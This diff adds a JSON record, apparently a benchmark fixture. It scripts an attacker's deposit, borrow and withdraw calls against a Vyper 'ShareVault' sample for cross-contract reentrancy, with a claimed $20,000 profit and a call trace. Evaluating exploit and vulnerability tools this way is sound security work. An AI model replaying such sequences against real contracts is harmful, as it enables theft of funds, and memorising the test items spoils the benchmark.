@@ -1,0 +1,108 @@
+{
+  "schema_version": 1,
+  "action_schema_version": 1,
+  "sample_id": "cross_reentrancy/Fixed_ShareVault.vy",
+  "dataset_version": "rq3-extended-v2",
+  "engine_version": "v2-extended",
+  "mode": "G",
+  "seed": 2,
+  "setup_id": "cross_reentrancy/Fixed_ShareVault.vy",
+  "actions": [
+    {
+      "k": "call",
+      "by": "attacker",
+      "fn": {
+        "$fn": {
+          "contract": "target",
+          "signature": "deposit()"
+        }
+      },
+      "args": [],
+      "value": {
+        "$tuple": [
+          "c",
+          {
+            "$int": "50000000000000000000"
+          }
+        ]
+      }
+    },
+    {
+      "k": "call",
+      "by": "attacker",
+      "fn": {
+        "$fn": {
+          "contract": "bank",
+          "signature": "borrow(uint256)"
+        }
+      },
+      "args": [
+        {
+          "$view": [
+            "target",
+            {
+              "$bytes": "ce7c2ac2"
+            },
+            "victim"
+          ]
+        }
+      ],
+      "value": {
+        "$tuple": [
+          "c",
+          {
+            "$int": "0"
+          }
+        ]
+      }
+    },
+    {
+      "k": "call",
+      "by": "attacker",
+      "fn": {
+        "$fn": {
+          "contract": "target",
+          "signature": "withdraw(uint256)"
+        }
+      },
+      "args": [
+        {
+          "$view": [
+            "target",
+            {
+              "$bytes": "ce7c2ac2"
+            },
+            "self"
+          ]
+        }
+      ],
+      "value": {
+        "$tuple": [
+          "c",
+          {
+            "$int": "0"
+          }
+        ]
+      }
+    }
+  ],
+  "oracle_claim": {
+    "oracle": "O1",
+    "profit_usd": 20000.0,
+    "victim_loss_usd": 0.0,
+    "functions": [
+      "deposit",
+      "withdraw"
+    ]
+  },
+  "expected_effect": {
+    "o1": true,
+    "o2": false
+  },
+  "trace": [
+    "attacker: target.deposit() value=50e18",
+    "attacker: bank.borrow(view:ce7c2ac2(victim))",
+    "attacker: target.withdraw(view:ce7c2ac2(self))"
+  ],
+  "artifact_hash": "d20e31a53477908418eff4b684cba3c8328105920e83c092e0b5e7941a41a8fc"
+}
